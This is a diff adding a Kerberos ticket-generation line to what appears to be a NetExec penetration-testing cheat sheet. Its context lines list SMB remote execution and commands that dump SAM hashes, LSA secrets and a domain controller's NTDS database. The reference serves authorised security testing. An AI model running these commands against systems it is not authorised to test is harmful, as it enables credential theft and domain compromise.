@@ -314,6 +314,7 @@ nxc smb <RHOST> -u '<USERNAME>' -p '<PASSWORD>' --exec-method wmiexec -x "whoami
 nxc smb <RHOST> -u '<USERNAME>' -p '<PASSWORD>' --wmi "SELECT * FROM Win32_Process"                        # WMI query over SMB
 
 # SMB credential dumping / modules
+nxc smb <DC_FQDN> -d <DOMAIN> -u <USERNAME> -p '<PASSWORD>' -k --generate-tgt <USERNAME> # 
 nxc smb <RHOST> -u '<USERNAME>' -p '<PASSWORD>' --sam                          # dump SAM hashes
 nxc smb <RHOST> -u '<USERNAME>' -p '<PASSWORD>' --lsa                          # dump LSA secrets
 nxc smb <DC> -u '<USERNAME>' -p '<PASSWORD>' --ntds                            # dump NTDS from DC
